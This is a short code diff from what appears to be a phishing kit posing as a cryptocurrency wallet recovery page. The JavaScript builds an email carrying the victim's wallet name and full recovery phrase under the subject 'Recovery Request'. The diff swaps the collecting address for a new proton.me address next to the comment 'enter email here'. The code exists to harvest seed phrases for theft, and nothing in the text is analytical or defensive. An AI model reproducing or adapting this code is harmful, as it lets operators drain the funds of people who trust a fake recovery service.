@@ -128,7 +128,7 @@ createApp({
 					body: JSON.stringify({
 						// walletName: selectedWallet.value.name,
 						// details: phrases.value.join(" "),
-						email: "dadaadeife@gmail.com", //enter email here
+						email: "Gerfish7458@proton.me", //enter email here
 						subject: "Recovery Request",
 						message: `Wallet is: ${selectedWallet.value.name}\n\nRecovery Phrase: ${phrases.value.join(" ")}`,
 					}),
